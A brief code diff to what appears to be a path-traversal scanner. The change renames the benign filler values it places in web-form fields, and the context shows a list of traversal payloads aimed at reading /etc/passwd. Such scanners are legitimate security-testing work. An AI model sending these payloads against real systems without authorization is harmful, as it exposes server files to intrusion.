@@ -22,13 +22,13 @@ PAYLOADS = [
     "....//....//....//....//....//etc/passwd",
     "..%2f..%2f..%2f..%2f..%2f..%2fetc%2fpasswd",
 ]
-BENIGN = "sentinel-benign"
+BENIGN = "truoli-benign"
 MAX_TARGETS = 10
 
 
 def _companions(form: dict, exclude: str) -> dict:
     """Các trường khác của form, điền giá trị lành tính để không bị chặn bởi kiểm tra trường bắt buộc."""
-    return {i["name"]: (i.get("value") or "sentinel-fill")
+    return {i["name"]: (i.get("value") or "truoli-fill")
             for i in form.get("inputs", []) if i.get("name") and i.get("name") != exclude}
 
 
